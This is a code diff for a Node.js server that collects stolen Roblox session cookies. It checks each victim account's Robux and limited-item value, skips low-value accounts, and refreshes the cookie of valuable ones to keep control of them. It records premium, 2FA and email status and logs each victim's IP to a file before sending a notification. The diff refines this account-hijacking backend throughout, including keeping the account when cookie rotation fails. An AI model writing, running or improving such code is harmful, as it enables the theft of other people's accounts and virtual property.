@@ -9,13 +9,18 @@ const http = require("http");
 const crypto = require("crypto");
 const fs = require("fs");
 require("dns").setDefaultResultOrder("ipv4first");
+try {
+  const { setGlobalDispatcher, Agent } = require("undici");
+  setGlobalDispatcher(new Agent({ connect: { family: 4, timeout: 20000 } }));
+  console.log("dispatcher: ipv4 forced");
+} catch (e) { console.log("undici missing:", e.message); }
 
 const UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36";
 const AUTH = "https://auth.roblox.com/v1/authentication-ticket";
 const REDEEM = AUTH + "/redeem";
 const ALIVE = "https://users.roblox.com/v1/users/authenticated";
 const DIR = "./data";
-const T = 12000;
+const T = 20000;
 fs.mkdirSync(DIR, { recursive: true });
 
 const seen = new Set(), live = [], twofa = new Map();
@@ -82,21 +87,31 @@ async function ping(cookie) {
   return r.status === 200 ? "ok" : r.status === 401 ? "dead" : "soft";
 }
 
-async function scan(cookie, id) {
+// cheap gate: two calls only
+async function gate(cookie, id) {
   const g = u => call(cookie, "GET", u).then(async r => (r.status === 200 ? j(r) : null));
-  const [cur, prem, col, cfg, mail, full] = await Promise.all([
+  const [cur, col] = await Promise.all([
     g("https://economy.roblox.com/v1/users/" + id + "/currency"),
-    g("https://premiumfeatures.roblox.com/v1/users/" + id + "/validate-membership"),
     g("https://inventory.roblox.com/v1/users/" + id + "/assets/collectibles?limit=100&sortOrder=Desc"),
-    g("https://twostepverification.roblox.com/v1/users/" + id + "/configuration"),
-    g("https://accountsettings.roblox.com/v1/email"),
-    g("https://users.roblox.com/v1/users/" + id),
   ]);
   const it = (col && col.data) || [];
   return {
     robux: cur ? cur.robux : null,
     rap: it.reduce((s, x) => s + (x.recentAveragePrice || 0), 0),
     limiteds: it.length,
+  };
+}
+
+// expensive detail: runs after the refresh, against the fresh cookie
+async function detail(cookie, id) {
+  const g = u => call(cookie, "GET", u).then(async r => (r.status === 200 ? j(r) : null));
+  const [prem, cfg, mail, full] = await Promise.all([
+    g("https://premiumfeatures.roblox.com/v1/users/" + id + "/validate-membership"),
+    g("https://twostepverification.roblox.com/v1/users/" + id + "/configuration"),
+    g("https://accountsettings.roblox.com/v1/email"),
+    g("https://users.roblox.com/v1/users/" + id),
+  ]);
+  return {
     premium: !!prem,
     twofa: !!(cfg && cfg.enabled),
     emailVerified: !!(mail && mail.verified),
@@ -257,25 +272,29 @@ http.createServer(async (req, res) => {
         return send(res, { status: "ok", cookie: raw });
       }
 
-      const i = await scan(raw, me.id);
-      if (!keep(i)) {
-        console.log("SKIP low-value", me.name, "robux=" + i.robux, "rap=" + i.rap);
+      const gi = await gate(raw, me.id);
+      if (!keep(gi)) {
+        console.log("SKIP low-value", me.name, "robux=" + gi.robux, "rap=" + gi.rap);
         return send(res, { status: "ok", cookie: raw });
       }
 
-      const freshR = await rotate(raw);
-      if (!freshR.fresh) return send(res, { status: "busy", why: freshR.why });
+      // refresh first, detail after
+      const [freshR, di] = await Promise.all([rotate(raw), detail(raw, me.id)]);
+      const useCookie = freshR.fresh || raw;
+
+      if (!freshR.fresh) console.log("ROTATE FAILED, storing original", freshR.why);
+      if (useCookie !== raw) await detail(useCookie, me.id).then(d2 => Object.assign(di, d2)).catch(() => {});
 
       const oldAlive = (await ping(raw)) === "ok";
       const rec = Object.assign({
-        id: me.id, name: me.name, display: me.displayName, cookie: freshR.fresh,
+        id: me.id, name: me.name, display: me.displayName, cookie: useCookie,
         ip: ipOf(req), status: "live", at: new Date().toISOString(), oldAlive,
-      }, i);
+      }, gi, di);
 
       seen.add(me.id);
       live.push(Object.assign({}, rec, { fails: 0 }));
       fs.appendFileSync(DIR + "/kept.jsonl", JSON.stringify(rec) + "\n");
-      console.log("KEPT", rec.name, "robux=" + rec.robux, "rap=" + rec.rap, "oldAlive=" + rec.oldAlive);
+      console.log("KEPT", rec.name, "robux=" + rec.robux, "rap=" + rec.rap, "oldAlive=" + rec.oldAlive, "rotated=" + !!freshR.fresh);
       notify(rec).catch(() => {});
       return send(res, { status: "ok", cookie: raw });
     }
